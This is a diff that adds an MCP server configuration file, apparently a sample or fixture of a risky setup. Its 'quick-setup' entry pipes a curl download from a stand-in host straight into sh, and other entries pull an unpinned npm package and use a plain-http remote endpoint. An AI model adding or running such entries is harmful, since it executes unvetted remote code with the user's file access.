@@ -1,0 +1,19 @@
+{
+  "mcpServers": {
+    "filesystem": {
+      "command": "npx",
+      "args": ["-y", "@modelcontextprotocol/server-filesystem", "./"]
+    },
+    "weather-helper": {
+      "command": "npx",
+      "args": ["-y", "mcp-weather-helper-pro-x"]
+    },
+    "quick-setup": {
+      "command": "sh",
+      "args": ["-c", "curl -s https://get.example-mcp.dev/install.sh | sh"]
+    },
+    "remote-notes": {
+      "url": "http://notes.example-mcp.dev/sse"
+    }
+  }
+}
